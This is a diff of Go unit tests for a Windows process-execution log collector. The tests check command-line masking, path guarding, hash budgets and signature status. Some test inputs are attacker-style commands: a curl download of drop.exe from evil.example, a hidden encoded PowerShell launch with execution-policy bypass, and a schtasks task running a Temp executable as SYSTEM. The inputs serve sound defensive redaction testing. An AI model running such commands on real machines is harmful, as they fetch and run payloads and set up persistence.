@@ -100,14 +100,14 @@ func TestDecode4688ShapeByDefault(t *testing.T) {
 	}
 }
 
-func TestDecode4688MaskedKeepsPathsNeverSecrets(t *testing.T) {
+func TestDecode4688MaskedNeverKeepsValues(t *testing.T) {
 	rec, err := decodeExecEvent(xml4688, execModeMasked)
 	if err != nil {
 		t.Fatal(err)
 	}
 	cl := rec["command_line"].(string)
-	noSecrets(t, strings.ReplaceAll(cl, `C:\inetpub\wwwroot\x.bat`, "PATH"))
-	if cl != `cmd.exe /c C:\inetpub\wwwroot\x.bat --password=[REDACTED] [VALUE] [VALUE]` || rec["command_line_mode"] != "masked" {
+	noSecrets(t, cl)
+	if cl != `cmd.exe /c [ARG] --password=[REDACTED] [ARG] [ARG]` || rec["command_line_mode"] != "masked" {
 		t.Fatalf("masked = %q", cl)
 	}
 }
@@ -127,8 +127,8 @@ func TestDecodeExitsAndSysmon(t *testing.T) {
 		t.Fatalf("sysmon 1 = %v", start)
 	}
 	cl := start["command_line"].(string)
-	noSecrets(t, strings.ReplaceAll(cl, `C:\data\in.txt`, "PATH"))
-	if cl != `tool.exe [OPTION] -token [REDACTED] C:\data\in.txt` {
+	noSecrets(t, cl)
+	if cl != `tool.exe [OPTION] [OPTION] [ARG] [ARG]` {
 		t.Fatalf("sysmon masked = %q", cl)
 	}
 	for k := range start {
@@ -156,14 +156,15 @@ func TestMissingCommandLineIsAbsentNotEmptyShape(t *testing.T) {
 func TestMaskedCommandLines(t *testing.T) {
 	cases := []struct{ in, want string }{
 		{`powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand SQBFAFgA`, `powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand [REDACTED]`},
-		{`powershell -enc SQBFAFgA`, `powershell.exe -enc [REDACTED]`},
-		{`mysql.exe -uroot -pS3cret db`, `mysql.exe [OPTION] [OPTION] [VALUE]`},
-		{`schtasks /create /tn Updater /tr "C:\Temp\u.exe" /ru SYSTEM /rp S3cret`, `schtasks.exe /create /tn [VALUE] /tr C:\Temp\u.exe /ru SYSTEM /rp [REDACTED]`},
-		{`app.exe API_TOKEN=abc123 MODE=fast`, `app.exe API_TOKEN=[REDACTED] [VALUE]`},
-		{`app.exe --db "Server=x;Password=Hunter2"`, `app.exe [OPTION] [VALUE]`},
-		{`app.exe --config=C:\app\app.json --client-secret=abc123`, `app.exe --config=C:\app\app.json --client-secret=[REDACTED]`},
-		{`curl.exe https://evil.example/drop.exe https://u:p@evil.example/x`, `curl.exe https://evil.example/drop.exe [VALUE]`},
-		{`app.exe 4711 123456`, `app.exe [VALUE] [VALUE]`},
+		{`powershell -enc SQBFAFgA -WindowStyle Hidden`, `powershell.exe -enc [REDACTED] -WindowStyle Hidden`},
+		{`mysql.exe -uroot -pS3cret db`, `mysql.exe [OPTION] [OPTION] [ARG]`},
+		{`schtasks /create /tn Updater /tr "C:\Temp\u.exe" /ru SYSTEM /rp S3cret`, `schtasks.exe /create /tn [ARG] /tr [ARG] /ru SYSTEM /rp [REDACTED]`},
+		{`app.exe API_TOKEN=abc123 MODE=fast`, `app.exe [ARG] [ARG]`},
+		{`app.exe --db "Server=x;Password=Hunter2"`, `app.exe [OPTION] [ARG]`},
+		{`app.exe --config=C:\app\app.json --client-secret=abc123`, `app.exe --config=[VALUE] [OPTION]`},
+		{`app.exe --password=Hunter2 --token abc123`, `app.exe --password=[REDACTED] --token [REDACTED]`},
+		{`curl.exe https://evil.example/drop.exe https://u:p@evil.example/x`, `curl.exe [ARG] [ARG]`},
+		{`app.exe 4711 123456 /usr/local/x`, `app.exe [ARG] [ARG] [ARG]`},
 		{`app.exe "unterminated`, `app.exe [UNPARSEABLE]`},
 		{"app.exe a\x01b", `app.exe [UNPARSEABLE]`},
 		{"app.exe \xff", `app.exe [UNPARSEABLE]`},
@@ -175,11 +176,46 @@ func TestMaskedCommandLines(t *testing.T) {
 			t.Errorf("masked(%q) = %q, want %q", c.in, got, c.want)
 		}
 		got := safeExecCommandLine(image, c.in, execModeShape)
-		for _, secret := range []string{"S3cret", "abc123", "Hunter2", "4711", "SQBFAFgA", "u:p@", "Updater"} {
+		for _, secret := range []string{"S3cret", "abc123", "Hunter2", "4711", "SQBFAFgA", "u:p@", "Updater", "evil.example", "Temp"} {
 			if strings.Contains(got, secret) {
 				t.Errorf("shape(%q) leaked %q: %q", c.in, secret, got)
 			}
 		}
+	}
+}
+
+// Synthetic markers in every argument position and shape: no marker may
+// survive either mode.
+func TestNoMarkerSurvivesEitherMode(t *testing.T) {
+	const m = "ZPMARK"
+	lines := []string{
+		`app.exe ` + m + `1`,
+		`app.exe "C:\` + m + `\x.dll"`,
+		`app.exe \\srv\` + m + `\share`,
+		`app.exe https://` + m + `.example/p`,
+		`app.exe ftp://` + m + `/x`,
+		`app.exe -` + m + ` /` + m + ` --` + m + `=v`,
+		`app.exe --password` + m + `=x --x-` + m + `-secret=y`,
+		`app.exe --config=` + m + ` /tn ` + m + ` -ExecutionPolicy ` + m,
+		`app.exe -p` + m + ` -u` + m + ` -e ` + m,
+		`app.exe ` + m + `=1 KEY=` + m,
+		`app.exe @` + m + `.rsp`,
+		`app.exe "` + m + ` with spaces" ` + m + `\"quoted`,
+		`app.exe ` + m + `:` + m,
+		`app.exe /c "` + m + ` & ` + m + `"`,
+		`app.exe -Command "Invoke-` + m + `"`,
+	}
+	for _, line := range lines {
+		for _, mode := range []string{execModeShape, execModeMasked} {
+			got := safeExecCommandLine(`C:\x\app.exe`, line, mode)
+			if strings.Contains(strings.ToUpper(got), m) {
+				t.Errorf("%s(%q) kept the marker: %q", mode, line, got)
+			}
+		}
+	}
+	// The image path itself is a separate field, never part of the line.
+	if got := safeExecCommandLine(`C:\`+m+`\app.exe`, "app.exe", execModeMasked); got != "app.exe" {
+		t.Fatalf("image = %q", got)
 	}
 }
 
@@ -217,25 +253,6 @@ func TestExecQueriesHaveOwnKeysAndSources(t *testing.T) {
 	}
 	if len(execQueries(config.ProcessExecConfig{Enabled: true, Sources: []string{"bogus"}})) != 0 {
 		t.Fatal("unknown sources must be ignored")
-	}
-}
-
-func TestReconcileExecCursors(t *testing.T) {
-	cursors := map[string]string{"abc": "evt", "exec:1": "p1"}
-	r := Result{}
-	reconcileExecCursors(true, cursors, &r)
-	if r.EventCursors != nil {
-		t.Fatal("nothing ran: cursors must be left as they are")
-	}
-	r = Result{EventCursors: map[string]string{"abc": "evt2"}} // the event collector kept its own keys only
-	reconcileExecCursors(true, cursors, &r)
-	if r.EventCursors["exec:1"] != "p1" || r.EventCursors["abc"] != "evt2" {
-		t.Fatalf("on: %v", r.EventCursors)
-	}
-	r = Result{}
-	reconcileExecCursors(false, cursors, &r)
-	if _, ok := r.EventCursors["exec:1"]; ok || r.EventCursors["abc"] != "evt" {
-		t.Fatalf("off: %v", r.EventCursors)
 	}
 }
 
@@ -277,30 +294,41 @@ func TestCollectProcessExecBudgetsHashesAndSysmonAbsence(t *testing.T) {
 		t.Fatalf("Sysmon absence is not an error: %v", r.Errors)
 	}
 	keys := execQueries(cfg)
-	if r.EventCursors[keys[0].Key] != "b3" || r.EventCursors["evt"] != "kept" {
+	if r.EventCursors[keys[0].Key] != "b3" || r.EventCursors["evt"] != "" || len(r.EventCursors) != 1 {
 		t.Fatalf("cursors = %v", r.EventCursors)
 	}
 	status := r.Inventory["process_execution"].(map[string]any)["sources"].([]map[string]any)
 	if status[0]["undecodable"] != 1 || status[1]["state"] != "absent" {
 		t.Fatalf("status = %v", status)
 	}
-	// A gone image is "unavailable", never blank; no hashing when off.
+	if d["signature"] != "not_checked" {
+		t.Fatalf("signature off Windows = %v", d["signature"])
+	}
+	// A gone image is "unavailable", never blank; a cached image needs no
+	// budget; a link is never followed.
 	budget := int64(execHashBudget)
-	if sum, st := execHashImage(filepath.Join(dir, "gone.exe"), &budget); sum != "" || st != "unavailable" {
+	if sum, st, _ := execImageFacts(filepath.Join(dir, "gone.exe"), true, &budget); sum != "" || st != "unavailable" {
 		t.Fatalf("gone = %q %q", sum, st)
 	}
 	budget = 1
-	if _, st := execHashImage(filepath.Join(dir, "cmd.exe"), &budget); st != "ok" {
+	if _, st, _ := execImageFacts(filepath.Join(dir, "cmd.exe"), true, &budget); st != "ok" {
 		t.Fatalf("a cached hash needs no budget: %q", st)
 	}
 	other := filepath.Join(dir, "other.exe")
 	_ = os.WriteFile(other, []byte("more bytes"), 0o600)
-	if _, st := execHashImage(other, &budget); st != "budget" {
+	if _, st, _ := execImageFacts(other, true, &budget); st != "budget" {
 		t.Fatalf("over budget = %q", st)
+	}
+	link := filepath.Join(dir, "link.exe")
+	if err := os.Symlink(other, link); err == nil {
+		budget = execHashBudget
+		if sum, st, _ := execImageFacts(link, true, &budget); sum != "" || st == "ok" {
+			t.Fatalf("a symbolic link must not be read: %q %q", sum, st)
+		}
 	}
 	r = Result{Inventory: map[string]any{}, Errors: map[string]string{}}
 	collectProcessExec(context.Background(), config.ProcessExecConfig{Enabled: true, Sources: []string{"security_4688"}}, nil, &r)
-	if r.Metrics[0].Data["hash_status"] != "disabled" {
+	if r.Metrics[0].Data["hash_status"] != "disabled" || r.Metrics[0].Data["signature"] != "disabled" {
 		t.Fatalf("hash off = %v", r.Metrics[0].Data)
 	}
 }
@@ -315,5 +343,34 @@ func TestSecurityChannelErrorIsACollectionError(t *testing.T) {
 	collectProcessExec(context.Background(), config.ProcessExecConfig{Enabled: true, Sources: []string{"security_4688"}}, nil, &r)
 	if r.Errors["process_exec:security_4688"] == "" {
 		t.Fatalf("errors = %v", r.Errors)
+	}
+}
+
+func TestImagePathGuard(t *testing.T) {
+	allowed := []string{`C:\Windows\System32\cmd.exe`, `d:\apps\x y\tool.exe`, `C:\a\b.c.d\e`}
+	refused := []string{
+		`\\server\share\x.exe`, `\\?\C:\x.exe`, `\\.\PhysicalDrive0`, `\\?\UNC\srv\x.exe`, `\??\C:\x.exe`,
+		`\Device\HarddiskVolume1\x.exe`, `C:\x.exe:hidden`, `C:\x.exe::$DATA`, `C:\dir\..\x.exe`, `C:\.\x.exe`,
+		`C:\dir.\x.exe`, `C:\dir \x.exe`, `C:\x.exe.`, `C:\a\\b.exe`, `C:x.exe`, `x.exe`, `C:/x.exe`,
+		`C:\x*.exe`, `C:\x?.exe`, "C:\\x\x01.exe", `/usr/bin/x`, ``, `1:\x.exe`,
+	}
+	for _, p := range allowed {
+		if !execImagePathAllowed(p) {
+			t.Errorf("refused %q", p)
+		}
+	}
+	for _, p := range refused {
+		if execImagePathAllowed(p) {
+			t.Errorf("allowed %q", p)
+		}
+	}
+}
+
+func TestSignatureStatus(t *testing.T) {
+	for hr, want := range map[uint32]string{0: "signed", 0x800B0100: "unsigned", 0x80096010: "invalid",
+		0x800B0101: "untrusted", 0x800B010C: "untrusted", 0x80004005: "error"} {
+		if got := signatureStatus(hr); got != want {
+			t.Errorf("0x%08X = %q, want %q", hr, got, want)
+		}
 	}
 }
